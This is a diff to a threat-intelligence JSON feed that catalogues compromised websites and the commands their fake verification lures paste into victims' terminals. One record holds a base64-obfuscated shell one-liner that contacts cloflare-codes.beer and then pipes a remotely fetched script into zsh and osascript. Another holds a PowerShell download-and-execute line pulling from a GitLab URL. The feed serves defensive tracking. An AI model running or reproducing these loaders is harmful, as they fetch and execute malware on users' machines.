@@ -1,5 +1,20 @@
 [
   {
+    "UrlDomain": "www.rolas.de",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "217.160.0.64"
+    ],
+    "Related": [],
+    "Payload": "_b60b=0fc4dffed1;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC83NzMyZDc2MmJjNzkxZDkxNTZlYzA1MTA0NWMzMTcwN2Y2MjljYzc3ZTY3N2ZiYjlhOThmZWMyZTlkN2Q2OTdjJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxf3xvh900n40omld9fd4zdn",
+    "ScannedAt": "2026-12-08T19:43:58.900000+00:00"
+  },
+  {
     "UrlDomain": "arowisata.com",
     "DeliveryUrl": [
       "prediyama.icu"
@@ -7814,28 +7829,5 @@
     ],
     "ReportId": "cmx54xmzs02590oml6t446qgg",
     "ScannedAt": "2026-12-01T20:14:05.802000+00:00"
-  },
-  {
-    "UrlDomain": "rotho.lt",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148",
-      "https://platform.twitter.com/jot.html"
-    ],
-    "IP": [
-      "194.135.87.42"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
-    ],
-    "ReportId": "cmx53e179023h0oml0ookq0ug",
-    "ScannedAt": "2026-12-01T19:30:51.493000+00:00"
   }
 ]
